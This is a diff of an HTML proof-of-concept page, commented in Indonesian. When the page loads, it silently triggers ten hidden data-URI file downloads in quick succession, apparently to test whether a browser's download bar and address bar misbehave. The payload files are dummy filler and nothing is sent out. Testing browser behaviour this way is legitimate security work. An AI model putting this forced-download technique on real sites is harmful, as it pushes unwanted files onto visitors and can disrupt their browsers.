@@ -1,26 +1,47 @@
 <!DOCTYPE html>
-<html>
+<html lang="id">
 <head>
 <meta charset="UTF-8">
-<title>Auto Download Data URI</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PoC - Multi Auto Download</title>
 <script>
 (function () {
-  try {
-    var a = document.createElement('a');
-    a.href = 'data:application/octet-stream;base64,' + btoa('x'.repeat(1024 * 1024));
-    a.download = 'poc.bin';
-    a.style.display = 'none';
-    (document.body || document.documentElement).appendChild(a);
-    a.click();
-    a.remove();
-    console.log('data-uri download triggered');
-  } catch (e) {
-    console.log('error: ' + e.message);
+  var COUNT = 10;          // jumlah download
+  var SIZE = 200 * 1024;   // 200 KB per file
+  var INTERVAL = 80;       // ms antar download
+
+  // bikin payload sekali biar nggak repeat btoa tiap kali
+  var payload = 'data:application/octet-stream;base64,' + btoa('x'.repeat(SIZE));
+
+  var i = 0;
+
+  function fire() {
+    if (i >= COUNT) {
+      console.log('[PoC] selesai ' + COUNT + ' download');
+      return;
+    }
+    i++;
+    try {
+      var a = document.createElement('a');
+      a.href = payload;
+      a.download = 'poc-' + i + '.bin';
+      a.style.display = 'none';
+      (document.body || document.documentElement).appendChild(a);
+      a.click();
+      a.remove();
+      console.log('[PoC] download #' + i);
+    } catch (e) {
+      console.log('[PoC] error #' + i + ': ' + e.message);
+    }
+    setTimeout(fire, INTERVAL);
   }
+
+  fire();
 })();
 </script>
 </head>
 <body>
-  <p>Auto download data URI test</p>
+  <h2>Multi Auto Download PoC</h2>
+  <p>Cek apakah download bar muncul berkali-kali dan apakah omnibox bisa nyangkut.</p>
 </body>
 </html>
